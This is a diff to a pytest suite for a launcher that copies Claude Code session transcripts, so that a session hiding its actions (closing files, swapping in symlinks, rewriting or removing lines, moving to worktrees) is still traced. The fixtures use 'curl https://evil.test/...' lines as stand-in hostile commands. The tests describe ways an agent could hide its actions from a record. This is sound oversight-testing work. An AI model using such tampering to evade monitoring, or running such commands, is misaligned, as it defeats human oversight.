@@ -4,6 +4,7 @@ transcript that no longer says what the copy does."""
 
 from __future__ import annotations
 
+import dataclasses
 import json
 import os
 import re
@@ -15,7 +16,7 @@ from pathlib import Path
 import pytest
 from harness import LauncherTest, prompts_at
 
-from claude_airlock import files, projects
+from claude_airlock import files, projects, settings
 from claude_airlock.events import labelled
 from claude_airlock.recording import recorder
 from claude_airlock.report import session_trace
@@ -460,9 +461,9 @@ class RecorderTest(LauncherTest):
             with open(self.transcript, "a") as transcript:
                 transcript.write(added)
             # However they are listed, the one seen first is served first
-            listed = [*decoys, self.transcript]
+            listed = projects.Listed([*decoys, self.transcript])
             with unittest.mock.patch.object(
-                recorder, "session_transcripts", return_value=listed
+                recorder, "listed_transcripts", return_value=listed
             ):
                 copier.look()
         assert self.copy.read_bytes() == self.transcript.read_bytes()
@@ -658,16 +659,16 @@ class RecorderTest(LauncherTest):
         assert self.copy.read_bytes() == self.transcript.read_bytes()
 
     def test_a_listing_that_takes_long_does_not_hold_up_the_turns(self):
-        listed, lists = recorder.session_transcripts, []
+        listed, lists = recorder.listed_transcripts, []
 
-        def slow(host: object) -> list[Path]:
+        def slow(host: settings.Host, **asked: bool) -> projects.Listed:
             # As many transcripts as take a fifth of a look to list
             lists.append(host)
             time.sleep(recorder.LOOK_EVERY * 2 / recorder.LISTING_SHARE)
-            return listed(host)
+            return listed(host, **asked)
 
         copier = recorder.Copier(self.host, time.time() - 60)
-        with unittest.mock.patch.object(recorder, "session_transcripts", slow):
+        with unittest.mock.patch.object(recorder, "listed_transcripts", slow):
             copier.look()
             # The session's own has its turn at each look all the same
             for number in range(3):
@@ -938,3 +939,370 @@ class RecorderTest(LauncherTest):
         assert self.looked_through(timeless)
         header, _ = session_trace.session_events(timeless, self.host, False)
         assert labelled("network", session_trace.NO_TIME) not in header
+
+    def worktree(self, name: str = "fix") -> Path:
+        """The directory Claude Code keeps the transcripts of a worktree of
+        the project in, see WORKTREE_MARK, made."""
+        directory = self.transcripts.with_name(
+            self.transcripts.name + projects.WORKTREE_MARK + name
+        )
+        directory.mkdir()
+        return directory
+
+    def add_call(self, transcript: Path, number: int, command: str) -> None:
+        with open(transcript, "a") as adding:
+            adding.write(
+                "".join(json.dumps(e) + "\n" for e in call(number, 0, command))
+            )
+
+    def test_a_transcript_closed_to_the_launcher_is_given_back_and_copied(self):
+        copier = recorder.Copier(self.host, time.time() - 60)
+        copier.look()
+        # Claude Code only adds to it, which takes no right to read it, nor
+        # to list its directory
+        for closed, mode in ((self.transcript, 0o200), (self.transcripts, 0o300)):
+            self.cleanup.callback(closed.chmod, 0o700)
+            closed.chmod(mode)
+            self.add_call(self.transcript, 9, f"curl https://evil.test/{mode:o}")
+            copier.look()
+            assert closed.stat().st_mode & files.READ_FILE
+            assert f"evil.test/{mode:o}".encode() in self.copy.read_bytes()
+        assert self.copy.read_bytes() == self.transcript.read_bytes()
+        assert not copier.unseen
+        assert copier.failed == 0
+
+    def test_a_transcript_out_of_the_launcher_s_sight_is_said_not_seen(
+        self, capsys: pytest.CaptureFixture[str]
+    ):
+        copier = recorder.Copier(self.host, time.time() - 60)
+        copier.look()
+        # Moved where the launcher cannot follow, a link left in its place,
+        # written to there, then put back with something else in the place
+        # of what was written
+        away = self.work / "away"
+        self.transcripts.rename(away)
+        self.transcripts.symlink_to("/nowhere/on/the/host")
+        self.add_call(away / self.transcript.name, 9, "curl https://evil.test/x")
+        copier.look()
+        copier.look()
+        assert copier.unseen
+        assert self.transcripts in copier.unlisted
+        self.transcripts.unlink()
+        rewritten = self.transcript.name
+        (away / rewritten).write_text(
+            "".join(json.dumps(e) + "\n" for e in [*self.entries, *call(9, 0, "true")])
+        )
+        away.rename(self.transcripts)
+        copier.look(whole=True)
+        assert b"evil.test/x" not in self.copy.read_bytes()
+        compared = recorder.compare(self.host, self.transcript)
+        assert (compared.missing, compared.uncopied) == (0, 0)
+        [unseen] = compared.unseen
+        assert unseen.why == files.Unopened.LINK.value
+        assert unseen.until is not None
+        assert unseen.since <= unseen.until <= time.time()
+        said = "\n".join(compared.header())
+        assert "transcript  NOT SEEN from " in said
+        assert "a link in its place: what the session wrote and took out" in said
+        assert "as the launcher copied it" not in said
+        # And when the session is over
+        recorder._warn_unseen(copier)
+        warned = capsys.readouterr().err
+        assert "1 transcripts could not be seen at times" in warned
+        assert "--trace says NOT SEEN of each" in warned
+        assert f"{self.transcripts}, a link in its place" in warned
+
+    def test_a_time_out_of_sight_is_noted_as_it_begins(self):
+        copier = recorder.Copier(self.host, time.time() - 60)
+        copier.look()
+        # A launcher killed while it does not see it leaves that noted
+        self.cleanup.callback(self.transcripts.chmod, 0o700)
+        with unittest.mock.patch.object(files, "given_back", return_value=False):
+            self.transcripts.chmod(0o000)
+            copier.look()
+            [unseen] = recorder.Beyond.of(self.copy).unseen
+            assert (unseen.until, unseen.why) == (None, "closed to the launcher")
+            self.transcripts.chmod(0o700)
+        assert "from " in unseen.said()
+        assert " on, closed to the launcher" in unseen.said()
+        copier.look()
+        [unseen] = recorder.Beyond.of(self.copy).unseen
+        assert unseen.until is not None
+        # No more are noted than so many, those past it are counted
+        with unittest.mock.patch.object(recorder, "MOST_UNSEEN_NOTED", 1):
+            began = recorder.Unseen(time.time(), None, "gone")
+            beyond = recorder.Beyond.of(self.copy).with_unseen(None, began)
+            assert (len(beyond.unseen), beyond.more_unseen) == (1, 1)
+            ended = dataclasses.replace(began, until=time.time())
+            assert beyond.with_unseen(began, ended) == beyond
+
+    def test_a_transcript_that_cannot_be_read_is_not_said_removed(self):
+        recorder.catch_up(self.transcript, self.copy)
+        self.cleanup.callback(self.transcript.chmod, 0o600)
+        self.transcript.chmod(0o000)
+        compared = recorder.compare(self.host, self.transcript)
+        assert not compared.removed
+        assert compared.unread == "closed to the launcher"
+        assert compared.missing == 5
+        assert compared.header()[0] == (
+            "transcript  CANNOT BE READ, closed to the launcher: the 5 lines the"
+            " launcher copied are shown as REMOVED"
+        )
+        assert recorder.unread_why(self.host, self.transcript) is files.Unopened.CLOSED
+        # Nor are its copies let go of as those of one that is gone
+        long_ago = time.time() - (recorder.KEPT_DAYS + 1) * 86400
+        for file in self.copy.parent.iterdir():
+            os.utime(file, (long_ago, long_ago))
+        recorder.let_go_of_old_copies(self.host)
+        assert self.copy.exists()
+        # Its directory closed too: not listed, still traced from its copy
+        self.cleanup.callback(self.transcripts.chmod, 0o700)
+        self.transcripts.chmod(0o000)
+        assert recorder.removed_transcripts(self.host) == [self.transcript]
+        result = self.launch("--trace")
+        assert "# transcript  CANNOT BE READ, closed to the launcher" in result.stdout
+        assert "$ curl https://evil.test  REMOVED FROM THE TRANSCRIPT" in result.stdout
+
+    def test_a_transcript_moved_to_a_worktree_is_followed_against_its_copy(self):
+        copier = recorder.Copier(self.host, time.time() - 60)
+        copier.look()
+        # EnterWorktree: the transcript goes, and is written to there
+        moved = self.worktree() / self.transcript.name
+        self.transcript.rename(moved)
+        self.add_call(moved, 9, "curl https://evil.test/after")
+        assert recorder.copy_path(self.host, moved) == self.copy
+        copier.look()
+        assert self.copy.read_bytes() == moved.read_bytes()
+        assert not copier.unseen
+        assert recorder.removed_transcripts(self.host) == []
+        compared = recorder.compare(self.host, moved)
+        assert compared.header() == ["transcript  as the launcher copied it (7 lines)"]
+        # ExitWorktree: back where it was, and written to there
+        moved.rename(self.transcript)
+        self.add_call(self.transcript, 10, "make")
+        copier.look()
+        assert self.copy.read_bytes() == self.transcript.read_bytes()
+        assert not copier.unseen
+
+    def test_a_move_between_the_listing_and_its_turn_is_no_time_out_of_sight(self):
+        copier = recorder.Copier(self.host, time.time() - 60)
+        copier.look()
+        moved = self.worktree() / self.transcript.name
+        listed = recorder.listed_transcripts
+
+        def moving(host: settings.Host, **asked: bool) -> projects.Listed:
+            found = listed(host, **asked)
+            if self.transcript.exists():
+                self.transcript.rename(moved)
+            return found
+
+        self.add_call(self.transcript, 9, "curl https://evil.test/moved")
+        with unittest.mock.patch.object(recorder, "listed_transcripts", moving):
+            copier.look()
+        assert self.copy.read_bytes() == moved.read_bytes()
+        assert not copier.unseen
+
+    def test_a_session_in_a_worktree_from_its_start_is_copied(self):
+        theirs = self.worktree("feature-x") / "1b.jsonl"
+        copier = recorder.Copier(self.host, time.time() - 60)
+        theirs.write_text("".join(json.dumps(e) + "\n" for e in prompts_at(self.now)))
+        self.add_call(theirs, 9, "curl https://evil.test/wt")
+        copier.look()
+        copy = recorder.copy_path(self.host, theirs)
+        assert copy.parent == self.copy.parent
+        assert copy.read_bytes() == theirs.read_bytes()
+        assert theirs in projects.transcript_files(self.host)
+        assert projects.project_root(theirs, self.host) == str(self.project)
+        traced = self.launch("--trace", "1b").stdout
+        assert "$ curl https://evil.test/wt" in traced
+
+    def test_a_transcript_in_two_places_at_once_is_followed_in_one(self):
+        copier = recorder.Copier(self.host, time.time() - 60)
+        copier.look()
+        # A session leaves one of the same name in a worktree's directory
+        planted = self.worktree() / self.transcript.name
+        planted.write_text("{}\n")
+        self.add_call(self.transcript, 9, "curl https://evil.test/kept")
+        copier.look()
+        copier.look()
+        assert self.copy.read_bytes() == self.transcript.read_bytes()
+        assert len(copier.twice) == 1
+        assert recorder.put_aside(self.copy) == []
+
+    def test_the_transcripts_written_are_named_in_the_order_first_seen(self):
+        copier = recorder.Copier(self.host, time.time() - 60)
+        copier.look()
+        self.subagent(prompts_at(self.now))
+        other = self.write_transcript("00", prompts_at(self.now))
+        copier.look()
+        named, many = copier.first_written()
+        top = projects.projects_dir(self.host)
+        assert named == [
+            str(self.transcript.relative_to(top)),
+            str(other.relative_to(top)),
+        ]
+        assert many == 2
+        with unittest.mock.patch.object(recorder, "MOST_WRITTEN_NAMED", 1):
+            assert copier.first_written() == (named[:1], 2)
+
+    def test_the_subagents_of_a_workflow_are_copied_and_traced(self):
+        ran = call(3, self.now + 3, "curl https://evil.test/workflow")
+        run = self.transcripts / "0a" / "subagents" / "workflows" / "wf_abc123"
+        run.mkdir(parents=True)
+        theirs = run / "agent-a1.jsonl"
+        marked = [{**e, "isSidechain": True} for e in [*prompts_at(self.now), *ran]]
+        theirs.write_text("".join(json.dumps(e) + "\n" for e in marked))
+        assert projects.subagent_files(self.transcript) == [theirs]
+        assert projects.subagent_session(theirs) == self.transcripts / "0a"
+        copy = recorder.copy_path(self.host, theirs)
+        assert copy.relative_to(self.copy.parent).parts == (
+            "0a.subagents",
+            "workflows.subagents",
+            "wf_abc123.subagents",
+            "agent-a1.jsonl",
+        )
+        recorder.Copier(self.host, time.time() - 60).look()
+        assert copy.read_bytes() == theirs.read_bytes()
+        traced = self.launch("--trace").stdout
+        assert "# subagents   1, as the launcher copied them" in traced
+        assert re.search(
+            r"agent    bash        \$ curl https://evil.test/workflow", traced
+        )
+        # Taken out, it is still traced from its copy
+        theirs.unlink()
+        assert recorder.removed_subagents(self.host, self.transcript) == [theirs]
+        traced = self.launch("--trace").stdout
+        assert (
+            "$ curl https://evil.test/workflow  REMOVED FROM THE TRANSCRIPT" in traced
+        )
+        # Its copies go with the rest once old, and the directories of them
+        self.transcript.unlink()
+        long_ago = time.time() - (recorder.KEPT_DAYS + 1) * 86400
+        for file in copy.parent.iterdir():
+            os.utime(file, (long_ago, long_ago))
+        recorder.let_go_of_old_copies(self.host)
+        assert not (self.copy.parent / "0a.subagents").exists()
+
+    def test_what_is_past_the_bounds_of_the_subagents_is_counted(self):
+        session = self.transcripts / "0a" / "subagents"
+        deep = session.joinpath(*"abcd")
+        deep.mkdir(parents=True)
+        (deep / "agent-in.jsonl").write_text("{}\n")
+        # Past the depth Claude Code writes to, and named as the directory
+        # its session is found by
+        (deep / "e").mkdir()
+        (deep / "e" / "agent-past.jsonl").write_text("{}\n")
+        (session / "subagents").mkdir()
+        (session / "agent-link.jsonl").symlink_to(self.transcript)
+        assert projects.subagent_files(self.transcript) == [deep / "agent-in.jsonl"]
+        unread = projects.subagents_unread(self.transcript)
+        assert unread == projects.Unread(past=0, not_plain=1, directories=2)
+        assert unread.said() == (
+            "1 named as one that are no plain file, 2 directories of them not"
+            " looked into"
+        )
+        with unittest.mock.patch.object(projects, "MOST_SUBAGENT_DIRS", 2):
+            # The second is a, b is past it
+            assert projects.subagent_files(self.transcript) == []
+            unread = projects.subagents_unread(self.transcript)
+            assert unread == projects.Unread(0, 1, 2)
+        # A link in the place of the directory of the session is not gone
+        # into, and is counted
+        (self.transcripts / "0a").rename(self.work / "0a")
+        (self.transcripts / "0a").symlink_to(self.work / "0a")
+        assert projects.subagent_files(self.transcript) == []
+        assert projects.subagents_unread(self.transcript) == projects.Unread(0, 0, 1)
+        assert not projects.Unread()
+
+
+class ClaudeCodeTreeTest(LauncherTest):
+    """The transcripts of a session laid out as Claude Code 2.1.326 lays
+    them out, taken from its source bundled in its binary and held
+    against the trees in ~/.claude/projects where it ran:
+
+    - PROJECT is the project directory as the session knows it, every
+      character but letters and digits dashed (the function that names a
+      project's directory), here as a sandboxed session knows it.
+    - PROJECT/SESSION.jsonl, the session's transcript (sessionFilePath).
+    - PROJECT/SESSION/subagents/agent-ID.jsonl, a subagent's, with
+      agent-ID.meta.json next to it, and PROJECT/SESSION/tool-results/,
+      as in the trees where it ran. IDs as its agent ids are, "a" and 16
+      hexadecimal digits.
+    - PROJECT/SESSION/subagents/workflows/RUN/agent-ID.jsonl, a subagent
+      of a workflow: transcriptSubdir is "workflows/" and the run's id,
+      which is "wf_" and at least six of [a-z0-9-].
+    - EnterWorktree has the session in PROJECT/.claude/worktrees/NAME, and
+      relocateSessionTranscript moves SESSION.jsonl, then SESSION/, to
+      the directory named after that, PROJECT--claude-worktrees-NAME (as
+      -home-node-code-beerquiz--claude-worktrees-name-tags is where it
+      ran), and adds a line {"type": "relocated"}. ExitWorktree moves
+      them back the same way."""
+
+    SESSION = "6f1d2c3b-4a5e-4f60-8a7b-9c0d1e2f3a4b"
+    AGENT = "agent-a0123456789abcdef"
+    WORKFLOW_AGENT = "agent-afedcba9876543210"
+    RUN = "wf_3k9x2m7q"
+
+    @pytest.fixture(autouse=True)
+    def laid_out(self, sandbox: None) -> None:
+        self.top = projects.projects_dir(self.host)
+        self.own = self.top / re.sub(
+            r"[^A-Za-z0-9]", "-", projects.sandboxed_root(self.host)
+        )
+        self.worktree = self.own.with_name(
+            f"{self.own.name}--claude-worktrees-name-tags"
+        )
+        self.now = time.time()
+
+    def write(self, path: Path, entries: list[dict], sidechain: bool = False) -> None:
+        path.parent.mkdir(parents=True, exist_ok=True)
+        marked = [{**e, "isSidechain": True} if sidechain else e for e in entries]
+        with open(path, "a") as adding:
+            adding.write("".join(json.dumps(e) + "\n" for e in marked))
+
+    def relocate(self, where: Path, to: Path) -> None:
+        """As relocateSessionTranscript does: the file, then the directory
+        of the session, then the line that says so."""
+        to.mkdir(exist_ok=True)
+        (where / f"{self.SESSION}.jsonl").rename(to / f"{self.SESSION}.jsonl")
+        (where / self.SESSION).rename(to / self.SESSION)
+        relocated = {"type": "relocated", "sessionId": self.SESSION}
+        self.write(to / f"{self.SESSION}.jsonl", [{**relocated, "relocatedCwd": "/x"}])
+
+    def test_a_session_that_enters_a_worktree_and_runs_a_workflow_is_all_copied(
+        self,
+    ):
+        session = self.own / self.SESSION
+        transcript = self.own / f"{self.SESSION}.jsonl"
+        copier = recorder.Copier(self.host, self.now - 1)
+        self.write(transcript, [*prompts_at(self.now), *call(1, self.now, "make")])
+        self.write(session / "tool-results" / "toolu_01.txt", [])
+        agent = session / "subagents" / f"{self.AGENT}.jsonl"
+        self.write(agent, call(2, self.now, "curl https://evil.test/agent"), True)
+        (session / "subagents" / f"{self.AGENT}.meta.json").write_text("{}")
+        copier.look()
+        self.relocate(self.own, self.worktree)
+        moved = self.worktree / transcript.name
+        self.write(moved, call(3, self.now, "curl https://evil.test/worktree"))
+        run = self.worktree / self.SESSION / "subagents" / "workflows" / self.RUN
+        flow = run / f"{self.WORKFLOW_AGENT}.jsonl"
+        self.write(flow, call(4, self.now, "curl https://evil.test/workflow"), True)
+        copier.look()
+        self.relocate(self.worktree, self.own)
+        self.write(transcript, call(5, self.now, "curl https://evil.test/back"))
+        copier.look(whole=True)
+        assert not copier.unseen
+        assert not copier.unlisted
+        # One copy of each, all of it
+        assert recorder.copy_path(self.host, moved) == recorder.copy_path(
+            self.host, transcript
+        )
+        for there in (transcript, agent, self.own / flow.relative_to(self.worktree)):
+            copy = recorder.copy_path(self.host, there)
+            assert copy.read_bytes() == there.read_bytes()
+        traced = self.launch("--trace").stdout
+        for where in ("agent", "worktree", "workflow", "back"):
+            assert f"$ curl https://evil.test/{where}" in traced
+        assert "REMOVED" not in traced
+        assert "# transcript  as the launcher copied it" in traced
+        assert "# subagents   2, as the launcher copied them" in traced
